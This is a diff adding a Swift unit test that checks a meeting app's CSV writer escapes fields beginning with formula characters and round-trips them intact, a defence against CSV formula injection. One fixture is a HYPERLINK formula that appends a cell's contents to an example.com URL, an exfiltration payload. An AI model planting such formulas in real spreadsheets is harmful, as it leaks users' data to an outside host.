@@ -222,6 +222,26 @@ struct MeetingCSVTests {
         #expect(text.contains("[0:02] Ana\n"))
     }
 
+    @Test("no field starts as a spreadsheet formula, and each reads back as it was")
+    func formulaFields() throws {
+        let texts = ["=HYPERLINK(\"https://example.com/?d=\"&G2,\"Agenda\")", "+39 340 1234567", "- ship it\n- tell Ana", "@ana", "'=1+1", "'quoted'"]
+        let records = texts.map { text in
+            MeetingRecord(
+                id: text.replacingOccurrences(of: "\n", with: " "), title: text.replacingOccurrences(of: "\n", with: " "), createdAt: now,
+                summary: text, transcript: Transcript(segments: [], language: "en", modelName: "stub"), labels: ["-1", "ok"]
+            )
+        }
+        let written = MeetingCSV.write(records)
+        for row in CSVText.records(in: written).records {
+            #expect(!row.contains { field in field.first.map { "=+-@".contains($0) } ?? false }, "\(row)")
+        }
+        let read = try MeetingCSV.read(Data(written.utf8), now: now)
+        #expect(read.records.map(\.id) == records.map(\.id))
+        #expect(read.records.map(\.title) == records.map(\.title))
+        #expect(read.records.map(\.summary) == records.map(\.summary))
+        #expect(read.records.allSatisfy { $0.labels == ["-1", "ok"] })
+    }
+
     @Test("a bare date is the same row in another time zone")
     func bareDateKey() throws {
         let record = try #require(try MeetingCSV.read(Data("id,title,created\n2,Review,2026-12-02\n".utf8), now: now).records.first)
